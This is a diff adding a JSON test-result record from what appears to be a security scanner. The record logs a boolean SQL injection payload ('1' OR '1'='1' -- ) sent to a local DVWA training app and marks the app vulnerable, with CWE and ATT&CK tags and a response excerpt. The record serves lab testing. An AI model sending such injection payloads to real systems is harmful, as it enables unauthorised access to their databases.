@@ -1,0 +1,14 @@
+{
+  "timestamp_utc": "2026-12-11T15:02:44Z",
+  "module": "sqli",
+  "test": "boolean_or",
+  "target": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271%27+--+&Submit=Submit",
+  "owasp": "A03:2021",
+  "cwe": "CWE-89",
+  "attack": "T1190",
+  "vulnerable": true,
+  "request": "GET http://127.0.0.1:4280/vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271%27+--+&Submit=Submit",
+  "response_excerpt": "<!DOCTYPE html>\n\n<html lang=\"en-GB\">\n\n\t<head>\n\t\t<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\" />\n\n\t\t<title>Vulnerability: SQL Injection :: Damn Vulnerable Web Application (DVWA)</title>\n\n\t\t<link rel=\"stylesheet\" type=\"text/css\" href=\"../../dvwa/css/main.css\" />\n\n\t\t<link rel=\"icon\" type=\"\\image/ico\" href=\"../../favicon.ico\" />\n\n\t\t<script type=\"text/javascript\" src=\"../../dvwa/js/dvwaPage.js\"></script>\n\n\t</head>\n\n\t<body class=\"home\">\n\t\t<div id=\"container\">\n\n\t\t\t<div id=\"header\"",
+  "response_sha256": "8cc931ee86127653ea8a5b278729a664dc3be4acd99864f05aa27ebd2780e677",
+  "notes": "baseline_rows=1, filas_inyeccion=5 -> multiples filas confirman inyeccion booleana"
+}
